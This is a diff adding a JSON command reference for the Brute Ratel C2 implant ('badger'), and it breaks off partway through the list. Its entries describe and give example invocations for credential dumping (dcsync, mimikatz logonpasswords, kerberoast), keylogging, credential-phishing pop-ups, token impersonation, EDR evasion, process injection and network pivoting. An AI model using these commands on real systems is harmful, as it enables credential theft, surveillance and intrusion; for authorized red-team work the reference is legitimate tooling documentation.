@@ -1,0 +1,1572 @@
+{
+ "acl": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays access control lists (ACLs) of a file/folder",
+  "example": "acl C:\\Program Files\\PIM Solution\\bin path",
+  "mainArgs": "file path, folder path",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "addpriv": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Enable any required privilege as per Microsoft documentation at https://docs.microsoft.com/en-us/windows/win32/secauthz/privilege-constants",
+  "example": "addpriv SeLoadDriverPrivilege, addpriv SeDebugPrivilege",
+  "mainArgs": "privilege constant eg.: SeLoadDriverPrivilege, SeDebugPrivilege",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "applist": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays a list of applications installed on the host",
+  "example": "applist",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "arp": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays current ARP entries for all the network interfaces",
+  "example": "arp",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "cd": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Changes directory and supports SMB navigation",
+  "example": "cd C:\\<directory>",
+  "mainArgs": "directory",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "clear": {
+  "artifact": "NA",
+  "badgerType": "full, min, net",
+  "description": "Clears the configured argument for various badger commands",
+  "example": "clear parent",
+  "mainArgs": "One of the optional args",
+  "minimumArgCount": 2,
+  "optionalArg": "psimport, parent, child, spoof_args, dllblock, wmiconfig, vault, cfg, coffargs, module_stomp, winrm_config",
+  "supported_cmd": "get, set"
+ },
+ "clear cfg": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Disables Control Flow Guard for newly created processes/suspended processes to support module stomping",
+  "example": "clear cfg",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "clear cfg, run, suspended_run, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "clear child": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Clears the configured child process used for injection during fork and run",
+  "example": "clear child",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "get child, set child, run, suspended_run, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "clear coffargs": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Clears arguments configured for coffexec",
+  "example": "clear coffargs",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set_coffargs"
+ },
+ "clear dllblock": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Disables blocking of non-microsoft signed dlls from loading into newly created process during run, suspended_run and fork and run commands",
+  "example": "clear dllblock",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "clear dllblock, run, suspended_run, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "clear module_stomp": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Clears stomped module for 'coffexec/memexec'",
+  "example": "clear module_stomp",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set module_stomp"
+ },
+ "clear parent": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Clears PID configured for spoofing parent process",
+  "example": "clear parent",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "get parent, set parent, run, suspended_run, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "clear psimport": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Removes powershell module from badger's memory which was loaded using 'psimport' command",
+  "example": "clear psimport",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "psimport, psreflect"
+ },
+ "clear spoof_args": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Clears spoofed commandline argument for run, suspended_run and fork and run commands. Length of Spoofed commandline argument should be greater than or equal to the legitimate argument",
+  "example": "clear spoof_args",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "get spoof_args, set spoof_args, run, suspended_run, loadr, sharpreflect, psreflect, mimikatz"
+ },
+ "clear vault": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Removes all tokens stored in Token Vault",
+  "example": "vault",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "get token_vault, grab_token, impersonate, vault_remove"
+ },
+ "clear winrm_config": {
+  "artifact": "NA",
+  "badgerType": "full, net",
+  "description": "Resets configured winrm host, username and password for the 'pivot_winrm' command",
+  "example": "clear winrm_config",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "get winrm_config, set winrm_config, pivot_winrm"
+ },
+ "clear wmiconfig": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Resets configured WMI namespace and user credentials for 'wmiquery' and 'wmiexec' command",
+  "example": "clear wmiconfig",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "get wmiconfig, set wmiconfig, wmiquery, wmiexec"
+ },
+ "cls": {
+  "artifact": "NA",
+  "badgerType": "full, min, net",
+  "description": "Clears the terminal screen",
+  "example": "cls",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "coffexec": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Runs COFF files in memory and provides compatibility for execution of BOF written for CobaltStrike. To escape a quote (\"), a total of two extra quotes are required around the quote, eg.: \"\"\"Test\"\"\". This will escape the quote in the commandline as \"Test\"",
+  "example": "coffexec /home/paranoidninja/someobjectfile.o <args>",
+  "mainArgs": "object file path",
+  "minimumArgCount": 2,
+  "optionalArg": "arguments for object file",
+  "supported_cmd": "make_token, impersonate, set_coffargs, set module_stomp"
+ },
+ "cp": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Copies a file from a source path to a destination path.",
+  "example": "cp C:\\\\badger.exe C:\\\\windows\\\\system32\\\\badger.exe",
+  "mainArgs": "source, destination",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "crisis_monitor": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Starts a routine to check for critical events: User session change, Power Status, Shutdown/logoff events",
+  "example": "crisis_monitor",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "curl": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Sends a GET http/https request to a server",
+  "example": "curl ssl xyz.azureedge.net, curl ssl xyz.azureedge.net/tabs/features/, curl no-ssl 192.168.1.100:8443/tabs/features/",
+  "mainArgs": "ssl/no-ssl, domain name with url",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "dcenum": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Enumerates basic domain information",
+  "example": "dcenum",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "dcsync": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Dumps password hashes from a domain controller. Optionally takes an argument to dump only a single user's hash. Can be used with an impersonated token",
+  "example": "dcsync, dcsync administrator, dcsync administrator darkvortex.corp",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "username, domainname",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "disable_hwbp": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min, net",
+  "description": "Disables the usage of hardware breakpoints on badger for telemetry evasion. Disable against EDRs which track hardware breakpoints in the kernel",
+  "example": "disable_hwbp",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "dns_interval": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Changes DNS checkin interval frequency for every request. This is separate from sleep and jitter as DNS sends multiple requests to send a single set of command output",
+  "example": "dns_interval 500",
+  "mainArgs": "time in miliseconds",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "dnscache": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays the DNS cache of current host",
+  "example": "dnscache",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "download": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Downloads a file with a given path. Optionally takes an additional argument which can specify the number of bytes to send in every request",
+  "example": "download C:\\\\Windows\\\\System32\\\\drivers\\\\etc\\\\hosts 4096 (sends 4MB every request)",
+  "mainArgs": "filepath",
+  "minimumArgCount": 2,
+  "optionalArg": "size of download for every request",
+  "supported_cmd": "get downloads, stop_task"
+ },
+ "drivers": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Prints loaded drivers",
+  "example": "drivers",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "dumpclip": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Dumps user clipboard",
+  "example": "dumpclip",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "exit_process": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min, net",
+  "description": "Exits the process in which the badger is residing",
+  "example": "exit_process",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "exit_thread": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min, net",
+  "description": "Exits the thread in which the badger is residing (does not kill the process)",
+  "example": "exit_thread",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "fileinfo": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays basic file information such as size, creation time, last access time, and last write time",
+  "example": "fileinfo <filename>",
+  "mainArgs": "filename",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "get": {
+  "artifact": "NA",
+  "badgerType": "full, min, net",
+  "description": "Returns the configured argument for various badger commands. Some 'get' commands may not be available for min/net badgers",
+  "example": "get downloads",
+  "mainArgs": "One of the optional args",
+  "minimumArgCount": 2,
+  "optionalArg": "downloads, parent, tasks, child, tcppivot, spoof_args, malloc, threadex, wmiconfig, token_vault, killdate, env, start_address, obfsleep, module_stomp, sentinel_sleep, rop, winrm_config",
+  "supported_cmd": "clear, set"
+ },
+ "get child": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Prints the child process path configured for fork and run commands",
+  "example": "get child",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set child, clear child"
+ },
+ "get downloads": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "List all active downloads",
+  "example": "get downloads",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "download"
+ },
+ "get env": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Displays all the environmental variables set for the current process",
+  "example": "get env",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set env"
+ },
+ "get killdate": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Prints the configured killdate date for badger",
+  "example": "get killdate",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set killdate"
+ },
+ "get malloc": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Prints the fork and run's memory allocation technique for badger",
+  "example": "get malloc",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set malloc"
+ },
+ "get module_stomp": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Returns configured stomped module for 'coffexec/memexec'",
+  "example": "get module_stomp",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set module_stomp"
+ },
+ "get obfsleep": {
+  "artifact": "NA",
+  "badgerType": "full, min, net",
+  "description": "Returns default sleeping obfuscation technique. 0 = APC, 1 = Pooling-0, 2 = Pooling-1",
+  "example": "get obfsleep",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set obfsleep"
+ },
+ "get parent": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Prints the configured parent process Id spoofing the parent process",
+  "example": "get parent",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set parent, clear parent"
+ },
+ "get rop": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Returns the rop technique for threadex 13 (ROP Injection)",
+  "example": "get rop",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set rop, set threadex 13"
+ },
+ "get sentinel_sleep": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Returns configured sleep and jitter for ldap sentinel",
+  "example": "get sentinel_sleep",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set sentinel_sleep"
+ },
+ "get spoof_args": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Prints spoofed commandline argument configured for run, suspended_run and fork and run commands",
+  "example": "get spoof_args",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set spoof_args, clear spoof_args"
+ },
+ "get start_address": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Returns the start address of the badger to hide badger's entrypoint in memory",
+  "example": "get start_address",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set start_address"
+ },
+ "get tasks": {
+  "artifact": "NA",
+  "badgerType": "full, min, net",
+  "description": "Prints active asynchronous commands on the badger",
+  "example": "get tasks",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "All commands"
+ },
+ "get tcppivot": {
+  "artifact": "NA",
+  "badgerType": "full, net",
+  "description": "Prints all active TCP pivot listeners on the badger started using 'pivot_tcp' command",
+  "example": "get tcppivot",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "pivot_tcp"
+ },
+ "get threadex": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Prints the fork and run's thread execution technique for badger",
+  "example": "get threadex",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set threadex"
+ },
+ "get token_vault": {
+  "artifact": "NA",
+  "badgerType": "full, min",
+  "description": "Displays harvested tokens stored in the vault",
+  "example": "get token_vault",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "grab_token, impersonate, vault_remove, clear vault"
+ },
+ "get winrm_config": {
+  "artifact": "NA",
+  "badgerType": "full, net",
+  "description": "Returns the winrm configuration for 'pivot_winrm' command",
+  "example": "get winrm_config",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set winrm_config, clear winrm_config, pivot_winrm"
+ },
+ "get wmiconfig": {
+  "artifact": "NA",
+  "badgerType": "full",
+  "description": "Returns the configured WMI namespace and user credentials for 'wmiquery' and 'wmiexec' command",
+  "example": "get wmiconfig",
+  "mainArgs": "NA",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set wmiconfig, clear wmiconfig, wmiquery, wmiexec"
+ },
+ "get_system": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Elevates user privileges to SYSTEM (Requires admin rights). If you are a domain user, this will make you lose domain rights since SYSTEM is a local user",
+  "example": "get_system",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "revtoken"
+ },
+ "grab_token": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Generates a duplicate token from the primary token of a process and stores it in Token Vault. Use 'get token_vault' to view all the stored tokens in the vault.",
+  "example": "grab_token <pid>",
+  "mainArgs": "process id",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "get token_vault, impersonate, vault_remove, clear vault"
+ },
+ "help": {
+  "artifact": "NA",
+  "badgerType": "full, min, net",
+  "description": "Prints this help message",
+  "example": "help, help <command>",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "icmp_ping": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Sends an ICMP request to check the alive status of the host/IP",
+  "example": "icmp_ping 192.168.0.1",
+  "mainArgs": "host IP",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "idletime": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Prints the user idletime",
+  "example": "idletime",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "impersonate": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Impersonate an existing token from token vault using a username or an ID in front of username from token vault. Use 'grab_token' to extract and save a token to the vault.",
+  "example": "impersonate DC01\\paranoidninja, impersonate 1",
+  "mainArgs": "username as specified in 'get token_vault' command",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "grab_token, get token_vault, vault_remove, clear vault"
+ },
+ "ipstats": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Extracts network adapter information including virtual VPN adapter information",
+  "example": "ipstats",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "kerberoast": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Kerberoasts a given SPN and returns a service ticket in hex format. Ticket can be converted to Hashcat format using the 'krb5decoder' tool from the Brute Ratel package",
+  "example": "kerberoast mssqlsvc/vortexdc",
+  "mainArgs": "full service principal name",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "keylogger": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Logs keystrokes of the target user. Use 'stop_task' command to stop the keylogger and get the logged output",
+  "example": "keylogger",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "kill": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Kills a process with a given PID",
+  "example": "kill 1234",
+  "mainArgs": "process Id",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "list_modules": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Lists DLLs loaded in current or a target process. To find target process modules, supply a pid",
+  "example": "list_modules <pid>",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "pid to enumerate dlls",
+  "supported_cmd": "stop_task"
+ },
+ "loadr": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Loads a reflective DLL into a target process",
+  "example": "loadr /home/paranoidninja/some.dll someargs",
+  "mainArgs": "local library path",
+  "minimumArgCount": 2,
+  "optionalArg": "library arguments",
+  "supported_cmd": "set malloc, set threadex, set child, set parent, set argument, set dllblock, set spoof_args, set cfg"
+ },
+ "local_sessions": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays connected and disconnected console/RDP sessions on the current host",
+  "example": "local_sessions",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "lockws": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Locks user workstation",
+  "example": "lockws",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "lookup": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Performs a network lookup of a given domain/hostname",
+  "example": "lookup google.com, lookup DC01",
+  "mainArgs": "host to lookup",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "ls": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Prints files and folders from current directory, a given directory path or a target share path",
+  "example": "ls, ls C:\\bruteratel\\, ls \\\\DC01\\C$\\",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "destination path",
+  "supported_cmd": "make_token, impersonate, stop_task"
+ },
+ "lsdr": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Prints locally mounted drives",
+  "example": "lsdr",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "make_token": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Creates an impersonated token from a given domain/host, username and password",
+  "example": "make_token <local/network> <domain/host> <username> <password>, make_token network bruteratel.corp administrator admin@123",
+  "mainArgs": "tokentype: local/network, domain/host, username, password",
+  "minimumArgCount": 5,
+  "optionalArg": "NA",
+  "supported_cmd": "All network commmds except process creation"
+ },
+ "memdump": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "(only x64 support) Extracts the memory of a process from the PID without calling MiniDumpWriteDump and downloads it to the Ratel server without touching disk (Shadowcloak style)",
+  "example": "memdump <pid>",
+  "mainArgs": "pid of the process's memory to dump",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "memexec": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Runs a PE in memory of the badger's process without generating any process creation artifacts. This command only supports MFC and Mingw, and does not support apiset standard libraries. To escape a quote (\"), a total of two extra quotes are required around the quote, eg.: \"\"\"Test\"\"\". This will escape the quote in the commandline as \"Test\"",
+  "example": "memexec /home/paranoidninja/Documents/mimikatz.exe \"coffee\" \"exit\"",
+  "mainArgs": "executable local path",
+  "minimumArgCount": 2,
+  "optionalArg": "commandline arguments for executable",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "memhook": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Adds a user defined hook using assembly opcodes on a given memory address",
+  "example": "memhook 7FFA82098440 4831C0C3 (performs [xor rax, rax; ret;] on 0x7FFA82098440)",
+  "mainArgs": "memory_address, asm_opcode",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "mimikatz": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Reflection enabled mimikatz by Benjamin Delphy. Uses usual mimikatz commands. Inline command arguments must be quoted",
+  "example": "mimikatz privilege::debug, mimikatz \"privilege::debug\" \"sekurlsa::logonpasswords\"",
+  "mainArgs": "mimikatz command",
+  "minimumArgCount": 2,
+  "optionalArg": "mimikatz arguments",
+  "supported_cmd": "set malloc, set threadex, set child, set parent, set argument, set dllblock, clear dllblock"
+ },
+ "mkdir": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Creates a directory on the badger's host",
+  "example": "mkdir C:\\bruteratel",
+  "mainArgs": "directory",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "mv": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Moves a file from a source path to a destination path",
+  "example": "mv C:\\\\badger.exe C:\\\\windows\\\\system32\\\\badger.exe",
+  "mainArgs": "source, destination",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "net": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Supports running predefined net-based user/group enumeration without using running net.exe",
+  "example": "- net users\n\t\t\t- net users DC01\n\t\t\t- net user paranoidninja\n\t\t\t- net user DC01 paranoidninja\n\t\t\t- net user bruteratel.corp paranoidninja,\n\t\t\t- net groups\n\t\t\t- net groups DC01\n\t\t\t- net group Administrators\n\t\t\t- net group DC01 Domain Admins\n\t\t\t- net group bruteratel.corp Domain Admins",
+  "mainArgs": "user/users/group/groups",
+  "minimumArgCount": 2,
+  "optionalArg": "username, target host/domain, groupname",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "net_use": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Adds or deletes a remote network resource locally",
+  "example": "net_use add <local drive> <remote path> <username> <password>, net_use add D: \\\\live.sysinternals.com\\tools, net_use del D:",
+  "mainArgs": "add, del, remote path, local drive",
+  "minimumArgCount": 3,
+  "optionalArg": "username, password",
+  "supported_cmd": "stop_task"
+ },
+ "netshares": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays shares on current or a target host. Additionally takes 'privs' as an argument to check for admin privs on the host",
+  "example": "netshares, netshares DC01, netshares DC01 privs",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "target host, privs",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "netstat": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays all TCP/UDP connections, listening ports, process names and PID",
+  "example": "netstat",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "stop_task"
+ },
+ "passpol": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Displays the password policy for current or target host",
+  "example": "passpol, passpol DC01",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "target host",
+  "supported_cmd": "make_token, impersonate"
+ },
+ "phantom_thread": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Executes a shellcode/reflective DLL into an existing 'alertable thread' using rop gadgets",
+  "example": "phantom_thread <pid> <tid> <rdll/shc> <local path of shellcode/rdll>",
+  "mainArgs": "process ID, thread ID, type of injection (rdll/shc), local path of the shellcode/rdll",
+  "minimumArgCount": 5,
+  "optionalArg": "NA",
+  "supported_cmd": "set malloc"
+ },
+ "phish_creds": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Runs a credential capturing pop-up (social engineering)",
+  "example": "phish_creds <pop up box title>, phish_creds \"Microsoft Outlook\"",
+  "mainArgs": "pop up box title",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "pivot_smb": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Connects to SMB badger over named pipe and uses custom encryption of Brute Ratel for communication",
+  "example": "pivot_smb \\\\.\\pipe\\mynamedpipe",
+  "mainArgs": "full named pipe",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "make_token, impersonate, stop_task"
+ },
+ "pivot_tcp": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Starts a tcp listener on the badger. Listener name should be a single word and cannot contain spaces",
+  "example": "pivot_tcp test 10000",
+  "mainArgs": "listener name, port",
+  "minimumArgCount": 3,
+  "optionalArg": "NA",
+  "supported_cmd": "get tcppivot, stop_task"
+ },
+ "pivot_winrm": {
+  "artifact": "WINAPI",
+  "badgerType": "full, net",
+  "description": "Runs a shell command on a remote host which has WINRM server enabled",
+  "example": "pivot_winrm ipconfig.exe",
+  "mainArgs": "shell command",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "set winrm_config, get winrm_config, clear winrm_config"
+ },
+ "portscan": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Performs a Full connect TCP port scan on a given hostname/ip and space separated port numbers or a port range. Scan will be conducted in the order they are provided in the arguments",
+  "example": "portscan 192.168.0.1 80 443 3389 1024-5000",
+  "mainArgs": "target host/ip, port",
+  "minimumArgCount": 3,
+  "optionalArg": "multiple ports, port range",
+  "supported_cmd": "stop_task"
+ },
+ "preview": {
+  "artifact": "WINAPI",
+  "badgerType": "full",
+  "description": "Reads the first 8192 bytes of a file. Use full path name when accessing shared drives",
+  "example": "preview passwords.txt, preview C:\\Windows\\system32\\Drivers\\etc\\hosts",
+  "mainArgs": "relative or absolute path of the file",
+  "minimumArgCount": 2,
+  "optionalArg": "NA",
+  "supported_cmd": "NA"
+ },
+ "ps": {
+  "artifact": "WINAPI",
+  "badgerType": "full, min",
+  "description": "Prints running processes with pid, ppid, user and full process path",
+  "example": "ps",
+  "mainArgs": "NA",
+  "minimumArgCount": 1,
+  "optionalArg": "NA",
+  "supported_cmd": "psgrep"
+ },
+ "ps_ex": {
